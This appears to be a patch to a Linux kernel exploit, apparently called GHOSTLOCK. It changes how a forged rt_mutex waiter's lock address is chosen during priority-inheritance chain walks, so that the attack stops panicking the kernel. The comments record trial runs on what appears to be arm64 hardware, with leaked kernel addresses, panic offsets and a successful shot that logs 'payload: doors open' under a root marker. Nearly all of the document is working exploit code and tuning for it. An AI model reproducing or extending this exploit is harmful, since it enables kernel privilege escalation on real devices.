@@ -1,0 +1,93 @@
+--- a/src/core/util.c
++++ b/src/core/util.c
+@@ -377,6 +377,10 @@
+  * from the previous prepare gives two distinct known-address mm locks, which is
+  * what keeps the PI walk off the reclaimed page entirely. */
+ uintptr_t prev_mm_struct;
++/* 0008: the lock used by the MOST RECENT walk.  A walk is destructive, but the
++ * measured evidence says reusing an old lock is fine as long as it is not the
++ * one walked immediately before -- see lock_mm_addr2(). */
++uintptr_t g_last_walked_lock;
+ 
+ /* ---- LOCK_MM: point the forged waiter's `lock` at a KNOWN kernel address ---
+  *
+@@ -430,13 +434,51 @@
+ /* slot 1's lock: the PREVIOUS prepare's leaked mm, never the same one slot 0
+  * just used.  Falls back to init_mm only if there is no previous mm, and prints
+  * which one it took, because "both passes on one lock" is a silent panic. */
++/* ---- 0008 (shots v1 / w1): slot 1 must not reuse the lock walked IMMEDIATELY
++ * before it -- but reusing an older one is exactly what the successful shot did.
++ *
++ * A walk is destructive: rt_mutex_dequeue/enqueue rewrite the owner's rb_node
++ * and rb_leftmost, and the erase consumes the entry.  So the question is which
++ * walked lock is fatal to hand out again.  The two measured shots answer it, and
++ * they disagree with "never reuse":
++ *
++ *   s1  (gl234, SUCCESS, rn-s1.log)
++ *       walk#1 lock=ffffff80302be730   W1
++ *       walk#2 lock=ffffff8057b05b30   W2 first store
++ *       slot1  lock=ffffff80302be730   <- walk#1's lock, reused 2 walks later
++ *       rn-s1.log:221 [GLROOT] payload: doors open
++ *
++ *   v1  (gl236, PANIC +0x14ac)
++ *       walk#1 lock=ffffff8033698330   W1
++ *       walk#2 lock=ffffff80146b8330   W1 retry
++ *       walk#3 lock=ffffff804fcf6330   W2 first store
++ *       slot1  lock=ffffff80146b8330   <- walk#2's lock, i.e. NOT the last one
++ *       rn-v1-pstore: pc : rt_mutex_adjust_prio_chain+0x14ac
++ *
++ * Both reuse a walked lock; only v1 dies.  The discriminator that fits both is
++ * adjacency: in v1 the reused lock is the one the previous walk just consumed,
++ * in s1 it is two walks back.  So the rule is adjacency, not history.
++ *
++ * w1 (gl237, this patch) is what over-fixing looks like: a full 8-entry history
++ * also rejects s1's geometry, slot1 falls back to the in-page LOCK2_OFF, and the
++ * run dies in the OLD signature rt_mutex_adjust_prio_chain+0x4b8 with the page
++ * lock -- strictly worse than v1.  A wider guard is not a safer guard.
++ *
++ * If the only candidate is the adjacent lock, return 0 so the caller keeps the
++ * baseline page lock; that fallback is not free (w1 measured +0x4b8) but it is
++ * bounded, and it keeps the arm64 BUG_ON(w->lock != lock) in rtmutex_common.h
++ * from being reached with two nodes on one chain. */
+ static uintptr_t lock_mm_addr2(void) {
+   const char *src = getenv("GHOSTLOCK_LOCK_SRC");
+   if (src && strcmp(src, "initmm") == 0)
+     return data_addr(DACE_INIT_MM_IMAGE) + LOCK_MM_DELTA;
+-  if (prev_mm_struct && prev_mm_struct != last_mm_struct)
+-    return prev_mm_struct + LOCK_MM_DELTA;
+-  return 0;
++  if (!prev_mm_struct || prev_mm_struct == last_mm_struct) return 0;
++  const uintptr_t cand = prev_mm_struct + LOCK_MM_DELTA;
++  /* 0008: slot 0's lock is never a legal slot-1 lock (two nodes on one chain),
++   * and neither is the lock the immediately preceding walk consumed. */
++  if (cand == last_mm_struct + LOCK_MM_DELTA) return 0;
++  if (cand == g_last_walked_lock) return 0;
++  return cand;
+ }
+ 
+ uintptr_t fake_lock;
+--- a/src/core/fops.c
++++ b/src/core/fops.c
+@@ -788,6 +788,11 @@
+     /* consumer fired: the PI walk derefed the crafted waiter and stored */
+     pr_info("mcast route won seq=%d walk#%d lock=%016zx\n", i, walk_id,
+             fake_lock);
++    /* 0008: remember the lock this walk just consumed, so slot 1 can refuse it.
++     * Recorded HERE, at the only point where a walk is known to have happened --
++     * a prepare that never routes is not a walked lock, and registering those
++     * (as an earlier attempt did) rejects locks that were never touched. */
++    g_last_walked_lock = fake_lock;
+     route_ok = 1;
+     route_last_step = 0;
+     route_last_errno = 0;
+--- a/src/core/common.h
++++ b/src/core/common.h
+@@ -222,6 +222,8 @@
+ extern uintptr_t fake_lock2;
+ extern uintptr_t fake_w02;
+ extern uintptr_t fake_task2;
++/* 0008: the lock consumed by the most recent successful PI walk (0 if none). */
++extern uintptr_t g_last_walked_lock;
+ void select_route_slot(int slot);
+ extern uintptr_t g_route_owner[2];
+ extern uintptr_t g_owner_pool[8];
